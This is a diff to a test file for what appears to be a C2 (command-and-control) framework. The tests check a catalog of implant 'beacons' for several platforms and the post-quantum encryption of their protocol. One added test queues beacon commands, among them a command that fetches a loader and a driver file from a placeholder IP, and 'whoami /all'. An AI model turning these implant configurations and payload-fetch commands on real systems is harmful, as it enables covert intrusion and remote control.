@@ -27,9 +27,22 @@ from modules.beacon_registry import list_beacons, load_catalog, resolve_beacon, 
 
 def test_registry_catalog_is_valid_and_contains_all_families():
     cat = load_catalog()
-    assert validate_catalog({"version": 1, "protocol": cat["protocol"], "defaults": cat["defaults"], "beacons": cat["beacons"]}) == []
+    assert (
+        validate_catalog(
+            {"version": 1, "protocol": cat["protocol"], "defaults": cat["defaults"], "beacons": cat["beacons"]}
+        )
+        == []
+    )
     ids = {row["id"] for row in list_beacons(enabled_only=True)}
-    assert {"go_linux", "go_windows", "go_macos", "beacon_windows", "blacksandbeacon_linux", "compressloader_windows", "blacksandbeacon_fileless_linux"} <= ids
+    assert {
+        "go_linux",
+        "go_windows",
+        "go_macos",
+        "beacon_windows",
+        "blacksandbeacon_linux",
+        "compressloader_windows",
+        "blacksandbeacon_fileless_linux",
+    } <= ids
     assert all(row["supported_protocols"] == ["hybrid_pq"] for row in list_beacons(enabled_only=True))
     resolved = resolve_beacon("go_linux", payload={"lhost": "192.0.2.10", "c2_port": 4444})
     assert resolved["protocol"]["id"] == "lazybeacon/2"
@@ -279,7 +292,7 @@ def test_go_protocol_source_uses_post_quantum_kem():
     root = Path(__file__).resolve().parent.parent
     for rel in ("sessions/implant/beacon_protocol.go", "sessions/beacon_protocol.go"):
         text = (root / rel).read_text(encoding="utf-8")
-        assert 'crypto/mlkem' in text
+        assert "crypto/mlkem" in text
         assert "X25519+ML-KEM-768" in text
         assert "AES-256-GCM" in text or "aes.NewCipher" in text
         assert "beaconProtocolMagic" in text
@@ -374,3 +387,14 @@ def test_c_beacons_use_lazybeacon_pq_sources():
     server_src = (bsb_root / "c2" / "server.py").read_text(encoding="utf-8")
     assert "generate_private_key" in server_src and "ec.SECP256R1()" in server_src
     assert "rsa.generate_private_key" not in server_src
+
+
+def test_lazybeacon_ack_matches_bof_base_command(tmp_path):
+    from modules.lazybeacon_server import _ack_command, _read_queue
+
+    config = {"SESSIONS_DIR": str(tmp_path)}
+    queue_path = tmp_path / "cmd_beacon_b1.json"
+    full = "bof:https://192.0.2.10:4444/bof/blister_loader http://192.0.2.10:8080/bof/blister.sys,blister"
+    queue_path.write_text(json.dumps([full, "whoami /all"]), encoding="utf-8")
+    assert _ack_command(config, "beacon_b1", "bof:https://192.0.2.10:4444/bof/blister_loader") is True
+    assert _read_queue(queue_path) == ["whoami /all"]
